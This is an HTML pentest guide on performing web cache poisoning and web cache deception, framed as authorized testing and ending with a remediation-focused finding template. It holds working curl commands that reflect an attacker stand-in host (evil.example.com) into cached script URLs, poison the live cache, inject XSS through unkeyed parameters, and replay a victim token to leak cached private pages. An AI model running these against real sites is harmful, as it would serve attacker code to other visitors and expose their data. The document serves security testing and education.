@@ -1,0 +1,357 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Web Cache Poisoning Attack | risks.dev</title>
+<meta name="description" content="Exploiting web cache mechanisms to serve malicious content to other users by poisoning cached responses through unkeyed headers and parameters during...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-web-cache-poisoning-attack">
+<meta property="og:title" content="Performing Web Cache Poisoning Attack | risks.dev">
+<meta property="og:description" content="Exploiting web cache mechanisms to serve malicious content to other users by poisoning cached responses through unkeyed headers and parameters during...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-web-cache-poisoning-attack">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Performing Web Cache Poisoning Attack</h1>
+<p class="lead">Exploiting web cache mechanisms to serve malicious content to other users by poisoning cached responses through unkeyed headers and parameters during authorized security tests.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>During authorized penetration tests when the application uses CDN or reverse proxy caching (Cloudflare, Akamai, Varnish, Nginx)</li>
+<li>When assessing web applications for cache-based vulnerabilities that could affect all users</li>
+<li>For testing whether unkeyed HTTP headers are reflected in cached responses</li>
+<li>When evaluating cache key behavior and cache deception vulnerabilities</li>
+<li>During security assessments of applications with aggressive caching policies</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li><strong>Authorization</strong>: Written penetration testing agreement explicitly covering cache poisoning testing</li>
+<li><strong>Burp Suite Professional</strong>: With Param Miner extension for automated unkeyed header discovery</li>
+<li><strong>curl</strong>: For manual cache testing with precise header control</li>
+<li><strong>Target knowledge</strong>: Understanding of the caching layer (CDN provider, cache headers)</li>
+<li><strong>Cache buster</strong>: Unique query parameter to isolate test requests from other users</li>
+<li><strong>Caution</strong>: Cache poisoning affects all users; test with cache-busting parameters first</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-identify-the-caching-layer-and-behavior">Step 1: Identify the Caching Layer and Behavior</h3>
+<p>Determine what caching infrastructure is in use and how the cache key is constructed.</p>
+<pre tabindex="0"><code># Check cache-related response headers
+curl -s -I &quot;https://target.example.com/&quot; | grep -iE \
+  &quot;(cache-control|x-cache|cf-cache|age|vary|x-varnish|x-served-by|cdn|via)&quot;
+
+# Common cache indicators:
+# X-Cache: HIT / MISS
+# CF-Cache-Status: HIT / MISS / DYNAMIC (Cloudflare)
+# Age: 120 (seconds since cached)
+# X-Varnish: 12345 67890 (Varnish)
+# Via: 1.1 varnish (Varnish/CDN proxy)
+
+# Determine cache key by testing variations
+# Cache key typically includes: Host + Path + Query string
+
+# Test 1: Same URL, two requests - check if second is cached
+curl -s -I &quot;https://target.example.com/page?cachebuster=test1&quot; | grep -i &quot;x-cache&quot;
+curl -s -I &quot;https://target.example.com/page?cachebuster=test1&quot; | grep -i &quot;x-cache&quot;
+# First: MISS, Second: HIT = caching is active
+
+# Test 2: Vary header behavior
+curl -s -I &quot;https://target.example.com/&quot; | grep -i &quot;vary&quot;
+# Vary: Accept-Encoding means Accept-Encoding is part of cache key</code></pre>
+<h3 id="s-step-2-discover-unkeyed-inputs-with-param-miner">Step 2: Discover Unkeyed Inputs with Param Miner</h3>
+<p>Use Burp&#39;s Param Miner to find headers and parameters not included in the cache key but reflected in responses.</p>
+<pre tabindex="0"><code># In Burp Suite:
+# 1. Install Param Miner from BApp Store
+# 2. Right-click target request &gt; Extensions &gt; Param Miner &gt; Guess headers
+# 3. Param Miner will test hundreds of HTTP headers
+# 4. Check results in Extender &gt; Extensions &gt; Param Miner &gt; Output
+
+# Common unkeyed headers to test manually:
+# X-Forwarded-Host, X-Forwarded-Scheme, X-Forwarded-Proto
+# X-Original-URL, X-Rewrite-URL
+# X-Host, X-Forwarded-Server
+# Origin, Referer
+# X-Forwarded-For, True-Client-IP</code></pre>
+<pre tabindex="0"><code># Manual testing for unkeyed header reflection
+# Add cache buster to isolate testing
+CB=&quot;cachebuster=$(date +%s)&quot;
+
+# Test X-Forwarded-Host reflection
+curl -s -H &quot;X-Forwarded-Host: evil.example.com&quot; \
+  &quot;https://target.example.com/?$CB&quot; | grep &quot;evil.example.com&quot;
+
+# Test X-Forwarded-Scheme
+curl -s -H &quot;X-Forwarded-Scheme: nothttps&quot; \
+  &quot;https://target.example.com/?$CB&quot; | grep &quot;nothttps&quot;
+
+# Test X-Original-URL (path override)
+curl -s -H &quot;X-Original-URL: /admin&quot; \
+  &quot;https://target.example.com/?$CB&quot;
+
+# Test X-Forwarded-Proto
+curl -s -H &quot;X-Forwarded-Proto: http&quot; \
+  &quot;https://target.example.com/?$CB&quot; | grep &quot;http://&quot;</code></pre>
+<h3 id="s-step-3-exploit-unkeyed-header-for-cache-poisoning">Step 3: Exploit Unkeyed Header for Cache Poisoning</h3>
+<p>Craft requests that poison cached responses with malicious content.</p>
+<pre tabindex="0"><code># Scenario: X-Forwarded-Host reflected in resource URLs
+# Normal response includes: &lt;script src=&quot;https://target.example.com/app.js&quot;&gt;
+# Poisoned: &lt;script src=&quot;https://evil.example.com/app.js&quot;&gt;
+
+# Step 1: Confirm reflection with cache buster
+curl -s -H &quot;X-Forwarded-Host: evil.example.com&quot; \
+  &quot;https://target.example.com/?cb=unique123&quot; | \
+  grep &quot;evil.example.com&quot;
+
+# Step 2: Poison the actual cached page (WITHOUT cache buster)
+# WARNING: This affects all users - only do with explicit authorization
+curl -s -H &quot;X-Forwarded-Host: evil.example.com&quot; \
+  &quot;https://target.example.com/&quot;
+
+# Step 3: Verify cache is poisoned
+curl -s &quot;https://target.example.com/&quot; | grep &quot;evil.example.com&quot;
+# If evil.example.com appears, the cache is poisoned
+
+# Attack with X-Forwarded-Proto for HTTP downgrade
+curl -s -H &quot;X-Forwarded-Proto: http&quot; \
+  &quot;https://target.example.com/?cb=unique456&quot;
+# May cause cached response to include http:// links, enabling MitM
+
+# Attack with multiple headers
+curl -s \
+  -H &quot;X-Forwarded-Host: evil.example.com&quot; \
+  -H &quot;X-Forwarded-Proto: https&quot; \
+  &quot;https://target.example.com/?cb=unique789&quot;</code></pre>
+<h3 id="s-step-4-test-web-cache-deception">Step 4: Test Web Cache Deception</h3>
+<p>Trick the cache into storing authenticated responses for public URLs.</p>
+<pre tabindex="0"><code># Web Cache Deception attack
+# The cache caches based on file extension (.css, .js, .jpg)
+# If the application ignores path suffixes:
+
+# Step 1: As victim (authenticated), visit:
+# https://target.example.com/account/profile/nonexistent.css
+# If the application returns the profile page (ignoring .css suffix)
+# AND the cache stores it because of .css extension...
+
+# Test application path handling
+curl -s -H &quot;Authorization: Bearer $VICTIM_TOKEN&quot; \
+  &quot;https://target.example.com/account/profile/test.css&quot; | \
+  grep -i &quot;email\|name\|balance&quot;
+
+# Step 2: As attacker (unauthenticated), request:
+curl -s &quot;https://target.example.com/account/profile/test.css&quot;
+# If victim's profile data is returned, cache deception is confirmed
+
+# Test various static extensions
+for ext in css js jpg png gif ico svg woff woff2 ttf; do
+  echo -n &quot;.$ext: &quot;
+  curl -s -H &quot;Authorization: Bearer $TOKEN&quot; \
+    -o /dev/null -w &quot;%{http_code} %{size_download}&quot; \
+    &quot;https://target.example.com/account/settings/x.$ext&quot;
+  echo
+done
+
+# Test path confusion patterns
+# /account/settings%2f..%2fstatic/style.css
+# /account/settings/..;/static/style.css
+# /account/settings;.css</code></pre>
+<h3 id="s-step-5-test-parameter-based-cache-poisoning">Step 5: Test Parameter-Based Cache Poisoning</h3>
+<p>Exploit unkeyed query parameters or parameter parsing differences.</p>
+<pre tabindex="0"><code># Unkeyed parameter (parameter not in cache key but reflected)
+# Using UTM parameters that are often excluded from cache keys
+curl -s &quot;https://target.example.com/?utm_content=&lt;script&gt;alert(1)&lt;/script&gt;&amp;cb=$(date +%s)&quot; | \
+  grep &quot;alert&quot;
+
+# Parameter cloaking via parsing differences
+# Backend sees: callback=evil, Cache key ignores: callback
+curl -s &quot;https://target.example.com/jsonp?callback=alert(1)&amp;cb=$(date +%s)&quot;
+
+# Fat GET request (body in GET request)
+curl -s -X GET \
+  -H &quot;Content-Type: application/x-www-form-urlencoded&quot; \
+  -d &quot;param=evil_value&quot; \
+  &quot;https://target.example.com/page?cb=$(date +%s)&quot;
+
+# Cache key normalization differences
+# Some caches normalize query string order, some don't
+curl -s &quot;https://target.example.com/page?a=1&amp;b=2&quot; # Cached as key1
+curl -s &quot;https://target.example.com/page?b=2&amp;a=1&quot; # Same key? Or different?
+
+# Test port-based cache poisoning
+curl -s -H &quot;Host: target.example.com:1234&quot; \
+  &quot;https://target.example.com/?cb=$(date +%s)&quot; | grep &quot;1234&quot;</code></pre>
+<h3 id="s-step-6-validate-impact-and-clean-up">Step 6: Validate Impact and Clean Up</h3>
+<p>Confirm the attack impact and ensure poisoned cache entries are cleared.</p>
+<pre tabindex="0"><code># Verify poisoned cache serves to other users
+# Use a different IP/User-Agent/session to verify
+curl -s -H &quot;User-Agent: CacheVerification&quot; \
+  &quot;https://target.example.com/&quot; | grep &quot;evil&quot;
+
+# Check cache TTL to understand exposure window
+curl -s -I &quot;https://target.example.com/&quot; | grep -i &quot;cache-control\|max-age\|s-maxage&quot;
+# max-age=3600 means poisoned for 1 hour
+
+# Clean up: Force cache refresh
+# Some CDNs allow purging via API
+# Cloudflare: API call to purge cache
+# Varnish: PURGE method
+curl -s -X PURGE &quot;https://target.example.com/&quot;
+# Or wait for TTL to expire
+
+# Document the cache poisoning window
+# Start time: when poison request was sent
+# End time: start time + max-age
+# Affected users: all users hitting the cached URL during the window</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Cache Key</strong></td>
+<td>The set of request attributes (host, path, query) used to identify cached responses</td>
+</tr>
+<tr>
+<td><strong>Unkeyed Input</strong></td>
+<td>HTTP headers or parameters not included in the cache key but reflected in responses</td>
+</tr>
+<tr>
+<td><strong>Cache Poisoning</strong></td>
+<td>Injecting malicious content into cached responses that are served to other users</td>
+</tr>
+<tr>
+<td><strong>Cache Deception</strong></td>
+<td>Tricking the cache into storing authenticated/private responses as public content</td>
+</tr>
+<tr>
+<td><strong>Vary Header</strong></td>
+<td>HTTP header specifying which request headers should be included in the cache key</td>
+</tr>
+<tr>
+<td><strong>Cache Buster</strong></td>
+<td>A unique query parameter used to prevent affecting the real cache during testing</td>
+</tr>
+<tr>
+<td><strong>TTL (Time to Live)</strong></td>
+<td>Duration a cached response remains valid before being refreshed</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Burp Suite Professional</strong></td>
+<td>Request interception and cache behavior analysis</td>
+</tr>
+<tr>
+<td><strong>Param Miner (Burp Extension)</strong></td>
+<td>Automated discovery of unkeyed HTTP headers and parameters</td>
+</tr>
+<tr>
+<td><strong>Web Cache Vulnerability Scanner</strong></td>
+<td>Automated cache poisoning detection tool</td>
+</tr>
+<tr>
+<td><strong>curl</strong></td>
+<td>Manual HTTP request crafting with precise header control</td>
+</tr>
+<tr>
+<td><strong>Varnishlog</strong></td>
+<td>Varnish cache debugging and log analysis</td>
+</tr>
+<tr>
+<td><strong>CDN-specific tools</strong></td>
+<td>Cloudflare Analytics, Akamai Pragma headers for cache diagnostics</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-1-x-forwarded-host-script-injection">Scenario 1: X-Forwarded-Host Script Injection</h3>
+<p>The application reflects the <code>X-Forwarded-Host</code> header in script src URLs. This header is not part of the cache key. Sending a request with <code>X-Forwarded-Host: evil.com</code> poisons the cache to load JavaScript from the attacker&#39;s server for all subsequent visitors.</p>
+<h3 id="s-scenario-2-web-cache-deception-on-account-page">Scenario 2: Web Cache Deception on Account Page</h3>
+<p>A Cloudflare-cached application ignores unknown path segments. Requesting <code>/account/profile/logo.png</code> returns the account page while Cloudflare caches it as a static image. Any unauthenticated user can then access the cached account page.</p>
+<h3 id="s-scenario-3-parameter-based-xss-via-cache">Scenario 3: Parameter-Based XSS via Cache</h3>
+<p>UTM tracking parameters are excluded from the cache key but rendered in the page HTML. Injecting <code>&lt;script&gt;</code> tags via <code>utm_content</code> parameter poisons the cache with stored XSS affecting all visitors.</p>
+<h3 id="s-scenario-4-cdn-cache-poisoning-via-host-header">Scenario 4: CDN Cache Poisoning via Host Header</h3>
+<p>Multiple applications are behind the same CDN. Manipulating the Host header causes the CDN to cache a response from one application under another application&#39;s cache key.</p>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Web Cache Poisoning Finding
+
+**Vulnerability**: Web Cache Poisoning via Unkeyed Header
+**Severity**: High (CVSS 8.6)
+**Location**: X-Forwarded-Host header on all pages
+**OWASP Category**: A05:2021 - Security Misconfiguration
+
+### Cache Configuration
+| Property | Value |
+|----------|-------|
+| CDN/Cache | Cloudflare |
+| Cache-Control | max-age=3600, public |
+| Unkeyed Headers | X-Forwarded-Host, X-Forwarded-Proto |
+| Affected Pages | All HTML pages (/*.html) |
+
+### Reproduction Steps
+1. Send request with X-Forwarded-Host: evil.example.com
+2. Response includes: &lt;link href=&quot;https://evil.example.com/style.css&quot;&gt;
+3. This response is cached by Cloudflare for 3600 seconds
+4. All subsequent visitors receive the poisoned response
+
+### Impact
+- JavaScript execution in all users' browsers (via poisoned script src)
+- Credential theft, session hijacking, defacement
+- Affects estimated 50,000 daily visitors during 1-hour cache window
+- Can be re-poisoned continuously for persistent attack
+
+### Recommendation
+1. Include X-Forwarded-Host and similar headers in the cache key via Vary header
+2. Do not reflect unkeyed headers in response content
+3. Configure the cache to strip unknown headers before forwarding to origin
+4. Use application-level hardcoded base URLs instead of deriving from headers
+5. Implement cache key normalization to prevent key manipulation</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-web-cache-poisoning-attack</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-param-miner-burp-extension">Param Miner (Burp Extension)</a>, <a href="/wiki/security-tools#t-web-cache-vulnerability-scanner">Web Cache Vulnerability Scanner</a>, <a href="/wiki/security-tools#t-curl">curl</a>, <a href="/wiki/security-tools#t-varnishlog">Varnishlog</a>, <a href="/wiki/security-tools#t-cdn-specific-tools">CDN-specific tools</a></li>
+<li><a href="/skills/performing-web-cache-poisoning-attack/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/testing-for-host-header-injection">Testing for Host Header Injection</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/performing-web-cache-deception-attack">Performing Web Cache Deception Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-http-request-smuggling">Exploiting HTTP Request Smuggling</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-idor-vulnerabilities">Exploiting IDOR Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-server-side-request-forgery">Exploiting Server-Side Request Forgery</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
